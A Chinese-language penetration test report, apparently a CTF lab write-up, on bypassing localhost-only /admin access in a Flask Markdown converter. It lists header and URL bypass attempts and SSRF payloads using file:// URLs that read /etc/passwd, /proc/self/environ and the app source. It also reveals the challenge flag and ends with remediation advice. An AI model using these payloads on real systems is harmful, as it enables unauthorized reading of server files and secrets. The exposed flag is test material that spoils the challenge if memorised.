@@ -1,0 +1,202 @@
+# Admin 接口访问控制绕过渗透测试报告
+
+## 1. 概述
+
+### 1.1 测试目标
+
+对目标地址 http://127.0.0.1:32838/ 进行渗透测试，核心目标为定位受限的 Admin 管理接口并绕过 localhost 访问限制，最终提取 flag 字符串。
+
+### 1.2 测试范围
+
+- 目标站点：http://127.0.0.1:32838/
+- 技术栈：Werkzeug/3.0.6 + Python/3.8.20 (Flask)
+- 测试内容：静态资源审计、路径枚举、访问控制绕过、SSRF 漏洞利用、Flag 提取与验证
+- 排除项：端口扫描其他主机、社会工程学、物理访问、对第三方服务的攻击
+
+### 1.3 执行计划
+
+测试按以下阶段递进执行：
+1. 静态资源与已知端点深度分析（CSS 审计、首页响应分析）
+2. /convert 端点功能探测（HTTP 方法矩阵测试）
+3. 隐藏 Admin 路径枚举（通用字典批量 fuzzing）
+4. localhost 访问控制绕过测试（请求头伪造、URL 解析差异、HTTP 动词/编码组合、SSRF）
+5. Flag 提取与验证
+6. 渗透测试结果汇总与风险记录输出
+
+---
+
+## 2. 执行过程与结果
+
+### 2.1 静态资源与已知端点深度分析
+
+#### 2.1.1 CSS 文件内容审计
+
+- 目标：http://127.0.0.1:32838/static/style.css
+- 结果：971 bytes，纯样式定义（body/header/main/form/ul/.result），无注释、无 @import/url() 引用、无非 /static/ 前缀的路径字符串
+- 结论：负向，未发现 Admin 路径线索
+
+#### 2.1.2 首页与静态目录响应分析
+
+- GET / (200 OK, 790B)：Markdown to HTML Converter 页面，表单 action=/convert (POST)，仅引用 /static/style.css，无注释、隐藏字段或额外路径
+- GET /static/ (404 NOT FOUND, 207B)：标准 Werkzeug 404 页面，无目录列表、无路径泄露
+- 结论：负向，两个端点均未发现 Admin 路径线索
+
+### 2.2 /convert 端点功能探测
+
+- OPTIONS /convert 返回 200 OK，Allow: OPTIONS, POST，确认仅支持这两种方法
+- POST /convert（空 body）触发 302 重定向至 /，响应体含 Flask session cookie 及提示 "Either URL or Markdown text is required!"
+- 结论：/convert 为普通 Markdown 转换业务接口，非隐藏 Admin 入口
+
+### 2.3 隐藏 Admin 路径枚举
+
+使用包含 21 个条目的通用管理路径字典进行批量 GET 枚举（基线 GET / 返回 200 OK, 790B）：
+
+| 路径 | 状态码 | 响应大小 | 备注 |
+|------|--------|----------|------|
+| /admin | 403 Forbidden | 213B | Werkzeug 标准禁止访问页面 |
+| 其余 20 个路径 | 404 Not Found | 207B | 已过滤排除 |
+
+- 结论：确认隐藏 Admin 接口路径为 `/admin`，服务端对其实施了访问控制（403）
+
+### 2.4 localhost 访问控制绕过测试
+
+#### 2.4.1 请求头伪造绕过
+
+对 /admin 接口执行 9 种请求头伪造测试：
+
+| 请求头 | 结果 |
+|--------|------|
+| X-Forwarded-For: 127.0.0.1 | 403 Forbidden |
+| X-Real-IP: 127.0.0.1 | 403 Forbidden |
+| X-Originating-IP: 127.0.0.1 | 403 Forbidden |
+| X-Remote-IP: 127.0.0.1 | 403 Forbidden |
+| X-Client-IP: 127.0.0.1 | 403 Forbidden |
+| Host: localhost | 403 Forbidden |
+| Host: 127.0.0.1 | 403 Forbidden |
+| Referer: http://127.0.0.1:32838/ | 403 Forbidden |
+| 基线（无额外头） | 403 Forbidden |
+
+- 结论：负向，服务端未通过常见代理/来源标识头判断 localhost 身份
+
+#### 2.4.2 URL 解析差异绕过
+
+| URL 变体 | 状态码 | 响应大小 |
+|----------|--------|----------|
+| /admin/ | 404 | 207B |
+| //admin | 403 | 213B |
+| /./admin | 404 | 207B |
+| /%2e%2e/admin | 404 | 207B |
+| /admin;.js | 404 | 207B |
+| /admin%00 | 404 | 207B |
+| /ADMIN | 404 | 207B |
+
+- 结论：负向，URL 路径变形均无效，服务端路由匹配严格且区分大小写
+
+#### 2.4.3 HTTP 动词与编码组合绕过
+
+| 变体 | 状态码 | 备注 |
+|------|--------|------|
+| OPTIONS /admin | 200 OK | Content-Length: 0，无响应体 |
+| HEAD /admin | 403 Forbidden | - |
+| /%252fadmin（双重编码） | 404 Not Found | - |
+| /admin;param=value | 404 Not Found | - |
+| Host: localhost:32838 | 403 Forbidden | - |
+
+- 结论：负向，所有 HTTP 动词与编码组合均未能绕过访问控制
+
+#### 2.4.4 SSRF via /convert url parameter
+
+**HTTP 回环 SSRF 测试：**
+
+| Payload | 结果 |
+|---------|------|
+| url=http://127.0.0.1:32838/admin | 302 重定向，Connection refused |
+| url=http://localhost:32838/admin | 302 重定向，参数未被识别 |
+| url=http://[::1]:32838/admin | 302 重定向，Connection refused |
+
+**file:// 协议 SSRF 测试：**
+
+| Payload | 状态码 | 结果 |
+|---------|--------|------|
+| file:///etc/passwd | 200 OK | 成功读取完整 /etc/passwd 内容 |
+| file:///proc/self/environ | 200 OK | 读取环境变量，HOME=/root，PYTHON_VERSION=3.8.20 |
+| file:///proc/1/cmdline | 200 OK | 进程命令为 `python app.py` |
+| file:///proc/self/cwd/app.py | 200 OK | 成功读取应用源码，提取到 Flag |
+| file:///app/flag.txt | 302 | 文件不存在 |
+| file:///flag.txt | 302 | 文件不存在 |
+| file:///flag | 302 | 文件不存在 |
+| file:///root/flag.txt | 302 | 文件不存在 |
+
+- 结论：HTTP 回环 SSRF 因服务端连接被拒失败，但 file:// 协议 SSRF 成功实现任意文件读取
+
+### 2.5 Flag 提取与验证
+
+通过 SSRF 读取 `file:///proc/self/cwd/app.py` 获取应用源码，从中直接提取 Flag：
+
+```
+FLAG = "flag{cbf59a8d-b5f1-4a8e-8286-0c249b14d682}"
+```
+
+- Flag 格式符合 CTF 规范 `flag{uuid}`
+- 来源：app.py 硬编码变量
+- 获取路径：POST /convert + url=file:///proc/self/cwd/app.py -> 200 OK -> 源码中 FLAG 变量
+
+### 2.6 源码审计关键发现
+
+通过 SSRF 读取的 app.py 源码确认以下关键信息：
+
+1. **Admin 接口访问控制逻辑**：`/admin` 和 `/admin/flag` 路由均通过 `request.remote_addr != '127.0.0.1'` 校验来源 IP，非 127.0.0.1 时返回 403
+2. **SSRF 漏洞根因**：`urllib.request.urlopen(url)` 未对协议和地址做任何限制，直接接受用户输入的 url 参数
+3. **Flag 存储方式**：硬编码在 app.py 源码中的全局变量 `FLAG`
+4. **应用配置**：Flask secret_key 为 'supersecretkey'，debug=False，监听 0.0.0.0:80
+
+---
+
+## 3. 漏洞记录
+
+### 3.1 SSRF 任意文件读取（High）
+
+- 目标：http://127.0.0.1:32838/convert
+- 类型：SSRF
+- 严重度：High
+- 触发参数：url
+- Payload：`file:///proc/self/cwd/app.py`
+- 描述：/convert 端点的 url 参数未对协议和地址做限制，urllib.request.urlopen 直接接受 file:// 协议，攻击者可读取服务器任意本地文件。通过该漏洞读取应用源码 app.py，直接获取硬编码的 Flag 字符串及 Admin 接口访问控制逻辑，完全绕过 localhost 限制。
+- 证据文件：
+  - 请求：/home/djx/yakit-projects/temp/http-request-2099553293.txt
+  - 响应：/home/djx/yakit-projects/temp/http-response-1559940325.txt
+
+### 3.2 已证伪的绕过方式
+
+| 绕过类别 | 测试数量 | 结果 |
+|----------|----------|------|
+| 请求头伪造（X-Forwarded-For/X-Real-IP/Host 等） | 9 种 | 全部 403，无效 |
+| URL 解析差异（尾部斜杠/双斜杠/编码/截断等） | 7 种 | 全部 403 或 404，无效 |
+| HTTP 动词/编码组合（HEAD/OPTIONS/双重编码等） | 4 种 | 无效（OPTIONS 返回 200 但无内容） |
+| HTTP 回环 SSRF（127.0.0.1/localhost/[::1]） | 3 种 | Connection refused，无效 |
+
+---
+
+## 4. 结论
+
+### 4.1 测试成果
+
+- 成功提取 Flag：`flag{cbf59a8d-b5f1-4a8e-8286-0c249b14d682}`
+- 确认核心漏洞：/convert 端点存在 SSRF 任意文件读取漏洞（High），支持 file:// 协议
+- 完成 6 个子任务阶段的系统性测试，覆盖静态分析、路径枚举、三类常规绕过手段及 SSRF 利用
+
+### 4.2 攻击链总结
+
+1. 通过 simple_crawler 发现 /、/convert、/static/style.css 三个端点
+2. 通过通用字典枚举定位 /admin 路径（403 Forbidden）
+3. 穷尽请求头伪造、URL 解析差异、HTTP 动词/编码组合三类常规绕过手段，均被证伪
+4. 转向 SSRF 方向，确认 /convert 端点 url 参数支持 file:// 协议
+5. 通过 file:///proc/1/cmdline 定位应用入口为 python app.py
+6. 通过 file:///proc/self/cwd/app.py 读取源码，直接提取硬编码 Flag
+
+### 4.3 修复建议
+
+1. 对 urllib.request.urlopen 的目标地址建立协议白名单（仅允许 http/https），禁止 file://、gopher://、dict:// 等危险协议
+2. 对目标地址实施 IP/域名黑名单，拦截内网地址、回环地址、链路本地地址及云元数据地址
+3. 将 Flag 等敏感数据从源码中移除，改用环境变量或独立配置文件存储
+4. 更换 Flask secret_key 为高强度随机值
